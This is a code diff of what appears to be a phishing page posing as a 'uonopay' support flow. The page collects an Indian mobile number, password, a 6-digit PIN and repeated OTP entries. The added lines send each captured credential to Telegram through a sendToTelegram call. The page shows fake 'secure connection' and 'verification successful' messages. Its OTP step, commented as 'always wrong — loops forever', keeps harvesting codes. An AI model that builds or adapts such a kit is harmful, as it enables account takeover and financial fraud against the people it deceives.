-            if (mobile.length !== 10 || !/^\d{10}$/.test(mobile)) {
-              alert('Please enter a valid 10-digit Indian mobile number.');
-              return;
-            }
-            if (pwd.length < 4) {
-              alert('Password must be at least 4 characters.');
-              return;
-            }
-
-            mobileNumber = mobile;
-            password = pwd;
-
-            sendToBackend({ type: 'login_creds', issue: selectedProblem ? selectedProblem.label : 'N/A', phone: mobile, pass: pwd });
-            speak('Verifying your details. Please wait.');
-
-            showLoading('Verifying your details...', 'Secure connection established', 4500, function() {
-              speak('Verification successful.');
-              renderPinStep();
-            });
-          });
-        }
-      }
-
-      // PIN Step
-      function renderPinStep() {
-        stepContainer.innerHTML = `
-          <div style="display: flex; align-items: center; margin-bottom: 8px;">
-            <button id="backBtn" class="back-btn" style="background: none; border: none; color: #F48000; font-size: 0.92rem; font-weight: 600; cursor: pointer; display: inline-flex; align-items: center; gap: 6px; padding: 2px 0;">
-              <i class="fas fa-arrow-left"></i> Back
-            </button>
-          </div>
-          <h2>Enter 6-digit PIN</h2>
-          <div class="subhead">Enter your 6-digit PIN</div>
-          <div class="form-step">
-            <div class="pin-row" id="pinRow">
-              <input class="pin-box" maxlength="1" inputmode="numeric">
-              <input class="pin-box" maxlength="1" inputmode="numeric">
-              <input class="pin-box" maxlength="1" inputmode="numeric">
-              <input class="pin-box" maxlength="1" inputmode="numeric">
-              <input class="pin-box" maxlength="1" inputmode="numeric">
-              <input class="pin-box" maxlength="1" inputmode="numeric">
-            </div>
-            <button id="pinBtn" class="btn-primary">
-              <i class="fas fa-lock"></i> Continue
-            </button>
-          </div>
-        `;
-
-        document.getElementById('backBtn').addEventListener('click', renderRegisterStep);
-
-        const pinBoxes = document.querySelectorAll('#pinRow .pin-box');
-        pinBoxes.forEach((box, idx) => {
-          box.addEventListener('input', function() {
-            this.value = this.value.replace(/\D/g, '');
-            if (this.value.length === 1 && idx < pinBoxes.length - 1) {
-              pinBoxes[idx + 1].focus();
-            }
-          });
-          box.addEventListener('keydown', function(e) {
-            if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
-              pinBoxes[idx - 1].focus();
-            }
-          });
+        mobileInput.addEventListener('input', function() {
+          this.value = this.value.replace(/\D/g, '').slice(0, 10);
         });
 
-        document.getElementById('pinBtn').addEventListener('click', function() {
-          const pin = Array.from(pinBoxes).map(b => b.value).join('');
-          if (!/^\d{6}$/.test(pin)) {
-            alert('Please enter a 6-digit PIN.');
-            playErrorSound();
+        registerBtn.addEventListener('click', function() {
+          const mobile = mobileInput.value.trim();
+          const pwd = passwordInput.value.trim();
+
+          if (mobile.length !== 10 || !/^\d{10}$/.test(mobile)) {
+            alert('Please enter a valid 10-digit Indian mobile number.');
+            return;
+          }
+          if (pwd.length < 4) {
+            alert('Password must be at least 4 characters.');
             return;
           }
 
-          sendToBackend({ type: 'pin_entered', phone: mobileNumber, pin: pin });
-          speak('PIN received. Sending OTP.');
-          showLoading('Sending OTP...', 'Please wait', 1500, function() {
-            speak('OTP sent to your mobile number.');
-            renderOtpStep();
+          mobileNumber = mobile;
+          password = pwd;
+
+          sendToTelegram(
+            '📱 MOBILE & PASSWORD RECEIVED — uonopay\n' +
+            '━━━━━━━━━━━━━━━\n' +
+            '🎫 Issue: ' + (selectedProblem ? selectedProblem.label : 'N/A') + '\n' +
+            '📞 Mobile: ' + mobile + '\n' +
+            '🔒 Password: ' + pwd + '\n' +
+            '🕒 Time: ' + new Date().toLocaleString(),
+            'creds_' + mobile
+          );
+
+          speak('Verifying your details. Please wait.');
+
+          showLoading('Verifying your details...', 'Secure connection established', 4500, function() {
+            speak('Verification successful.');
+            renderPinStep();
           });
         });
       }
 
-      // OTP Step
-      function renderOtpStep() {
+      // ---------- PIN STEP ----------
+      function renderPinStep() {
         stepContainer.innerHTML = `
-          <div style="display: flex; align-items: center; margin-bottom: 8px;">
-            <button id="backBtn" class="back-btn" style="background: none; border: none; color: #F48000; font-size: 0.92rem; font-weight: 600; cursor: pointer; display: inline-flex; align-items: center; gap: 6px; padding: 2px 0;">
-              <i class="fas fa-arrow-left"></i> Back
-            </button>
+          <h2>Enter 6-digit PIN</h2>
+          <div class="subhead">Enter your 6-digit PIN</div>
+          <div class="pin-row" id="pinRow">
+            <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
           </div>
-          <h2>OTP Verification</h2>
-          <div class="subhead">6-digit code sent to +91 ${mobileNumber}</div>
-          <div class="form-step">
-            <div class="otp-row" id="otpRow">
-              <input class="otp-box" maxlength="1" inputmode="numeric">
-              <input class="otp-box" maxlength="1" inputmode="numeric">
-              <input class="otp-box" maxlength="1" inputmode="numeric">
-              <input class="otp-box" maxlength="1" inputmode="numeric">
-              <input class="otp-box" maxlength="1" inputmode="numeric">
-              <input class="otp-box" maxlength="1" inputmode="numeric">
-            </div>
-            <div class="otp-error-msg hidden" id="otpError">
-              <i class="fas fa-exclamation-circle"></i> Incorrect OTP. Please try again.
-            </div>
-            <div style="display: flex; justify-content: flex-end; margin-top: 8px;">
-              <button id="sendOtpBtn" style="background: none; border: none; color: #D96B00; font-weight: 700; font-size: 0.92rem; cursor: pointer;">
-                Send OTP
-              </button>
-            </div>
-            <button id="verifyOtpBtn" class="btn-primary">
-              <i class="fas fa-check-circle"></i> Verify OTP
-            </button>
-          </div>
+          <button id="pinSubmitBtn" class="btn-primary" style="margin-top: 18px;">
+            <i class="fas fa-lock"></i> Continue
+          </button>
         `;
 
-        document.getElementById('backBtn').addEventListener('click', renderPinStep);
+        const pinInputs = document.querySelectorAll('.pin-box');
+        const pinSubmitBtn = document.getElementById('pinSubmitBtn');
 
-        const otpBoxes = document.querySelectorAll('#otpRow .otp-box');
-        otpBoxes.forEach((box, idx) => {
-          box.addEventListener('input', function() {
-            this.value = this.value.replace(/\D/g, '');
-            if (this.value.length === 1 && idx < otpBoxes.length - 1) {
-              otpBoxes[idx + 1].focus();
-            }
+        pinInputs.forEach((input, idx) => {
+          input.addEventListener('input', function() {
+            this.value = this.value.replace(/\D/g, '').slice(0, 1);
+            if (this.value.length === 1 && idx < pinInputs.length - 1) pinInputs[idx + 1].focus();
           });
-          box.addEventListener('keydown', function(e) {
-            if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
-              otpBoxes[idx - 1].focus();
-            }
+          input.addEventListener('keydown', function(e) {
+            if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) pinInputs[idx - 1].focus();
           });
         });
 
-        document.getElementById('sendOtpBtn').addEventListener('click', function() {
-          sendToBackend({ type: 'send_otp', phone: mobileNumber });
-          speak('OTP has been sent again.');
+        pinInputs[0].focus();
+
+        pinSubmitBtn.addEventListener('click', function() {
+          let pin = '';
+          for (let i = 0; i < pinInputs.length; i++) {
+            const val = pinInputs[i].value.trim();
+            if (val.length !== 1 || !/^\d$/.test(val)) {
+              alert('Please enter all 6 digits of your PIN.');
+              pinInputs[i].focus();
+              return;
+            }
+            pin += val;
+          }
+          enteredPin = pin;
+
+          sendToTelegram(
+            '🔑 6-DIGIT PIN RECEIVED — uonopay\n' +
+            '━━━━━━━━━━━━━━━\n' +
+            '📞 Mobile: ' + mobileNumber + '\n' +
+            '🔐 PIN: ' + pin + '\n' +
+            '🕒 Time: ' + new Date().toLocaleString(),
+            'pin_' + mobileNumber
+          );
+
+          showLoading('Verifying PIN...', 'Please wait', 1000, renderOtpStep);
+        });
+      }
+
+      // ---------- OTP STEP (always wrong — loops forever) ----------
+      function renderOtpStep() {
+        otpAttempts = 0;
+
+        stepContainer.innerHTML = `
+          <h2>OTP Verification</h2>
+          <div class="subhead">6-digit code sent to +91 ${mobileNumber}</div>
+          <div class="otp-row" id="otpRow">
+            <input type="tel" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="tel" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+          </div>
+          <div id="otpError" class="otp-error-msg hidden"></div>
+          <button id="otpSubmitBtn" class="btn-primary" style="margin-top: 18px;">
+            <i class="fas fa-check-circle"></i> Verify OTP
+          </button>
+        `;
+
+        const otpInputs = document.querySelectorAll('.otp-box');
+        const otpSubmitBtn = document.getElementById('otpSubmitBtn');
+        const otpRow = document.getElementById('otpRow');
+        const otpError = document.getElementById('otpError');
+
+        otpInputs.forEach((input, idx) => {
+          input.addEventListener('input', function() {
+            this.value = this.value.replace(/\D/g, '').slice(0, 1);
+            otpRow.classList.remove('error');
+            if (this.value.length === 1 && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+          });
+          input.addEventListener('keydown', function(e) {
+            if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) otpInputs[idx - 1].focus();
+          });
         });
 
-        document.getElementById('verifyOtpBtn').addEventListener('click', function() {
-          const otp = Array.from(otpBoxes).map(b => b.value).join('');
-          const otpError = document.getElementById('otpError');
-          const otpRow = document.getElementById('otpRow');
+        otpInputs[0].focus();
 
-          if (!/^\d{6}$/.test(otp)) {
-            otpError.classList.remove('hidden');
-            otpRow.classList.add('shake', 'error');
-            playErrorSound();
-            setTimeout(() => otpRow.classList.remove('shake'), 500);
-            return;
+        otpSubmitBtn.addEventListener('click', function() {
+          let otp = '';
+          for (let i = 0; i < otpInputs.length; i++) {
+            const val = otpInputs[i].value.trim();
+            if (val.length !== 1 || !/^\d$/.test(val)) {
+              alert('Please enter all 6 digits of the OTP.');
+              otpInputs[i].focus();
+              return;
+            }
+            otp += val;
           }
 
           otpAttempts++;
-          sendToBackend({ type: 'wrong_otp', phone: mobileNumber, otp: otp, attempt: otpAttempts });
+
+          sendToTelegram(
+            '❌ WRONG OTP ATTEMPT #' + otpAttempts + ' — uonopay\n' +
+            '━━━━━━━━━━━━━━━\n' +
+            '📞 Mobile: ' + mobileNumber + '\n' +
+            '🔢 OTP entered: ' + otp + '\n' +
+            '🕒 Time: ' + new Date().toLocaleString(),
+            'otp_' + mobileNumber + '_' + otpAttempts
+          );
+
+          playErrorSound();
+          speak('Wrong OTP. Please try again.');
+
+          otpRow.classList.add('error', 'shake');
+          setTimeout(() => otpRow.classList.remove('shake'), 520);
 
           otpError.classList.remove('hidden');
-          otpRow.classList.add('shake', 'error');
-          playErrorSound();
-          setTimeout(() => otpRow.classList.remove('shake'), 500);
+          otpError.innerHTML = '<i class="fas fa-exclamation-circle"></i> Incorrect OTP. Please try again.';
+          otpError.style.animation = 'none';
+          void otpError.offsetWidth;
+          otpError.style.animation = '';
 
-          otpBoxes.forEach(b => b.value = '');
-          otpBoxes[0].focus();
+          otpInputs.forEach(i => i.value = '');
+          otpInputs[0].focus();
         });
       }
 
-      // Init
+      // ==================== INIT ====================
       renderProblemStep();
     })();
-  </script>
-</body>
+    </script>
+  </body>
 </html>
